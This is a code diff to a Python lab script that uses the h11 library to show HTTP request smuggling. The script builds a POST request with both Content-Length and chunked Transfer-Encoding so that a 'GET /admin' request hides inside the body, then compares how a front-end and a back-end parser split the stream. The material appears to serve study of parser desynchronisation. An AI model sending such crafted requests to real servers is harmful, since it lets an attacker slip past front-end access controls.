@@ -7,19 +7,26 @@ sys.path.insert(0, H11_SRC)
 
 import h11  # noqa: E402
 
-# One TCP stream as an attacker sends it. The front-end is assumed to frame by
-# Content-Length (4 bytes); the back-end is assumed to frame by the final
-# Transfer-Encoding (chunked, empty body).
-RAW = (
-    b'POST /upload HTTP/1.1\r\n'
-    b'Host: lab\r\n'
-    b'Content-Length: 5\r\n'
-    b'Transfer-Encoding: chunked\r\n'
-    b'\r\n'
-    b'0\r\n\r\n'
+# One TCP stream as an attacker sends it. The front-end frames by
+# Content-Length; the back-end frames by the final Transfer-Encoding
+# (chunked, empty body). Content-Length covers the chunked terminator AND
+# the hidden GET request, so the front-end consumes the hidden request as
+# part of the POST body. The back-end ends the chunked body at 0\r\n\r\n and
+# parses the remaining bytes as a second request.
+SMUGGLED = (
     b'GET /admin HTTP/1.1\r\n'
     b'Host: lab\r\n'
     b'\r\n'
+)
+BODY = b'0\r\n\r\n' + SMUGGLED
+CL = len(BODY)
+RAW = (
+    b'POST /upload HTTP/1.1\r\n'
+    b'Host: lab\r\n'
+    b'Content-Length: ' + str(CL).encode() + b'\r\n'
+    b'Transfer-Encoding: chunked\r\n'
+    b'\r\n'
+    + BODY
 )
 
 
@@ -64,7 +71,8 @@ def h11_messages(raw):
 
 
 def main():
-    print('raw bytes: %d' % len(RAW))
+    print('raw bytes: %d, content-length: %d, hidden request bytes: %d'
+          % (len(RAW), CL, len(SMUGGLED)))
     print('--- front-end view: Content-Length first ---')
     messages, remainder = parse_with_content_length(RAW)
     for start_line, body in messages:
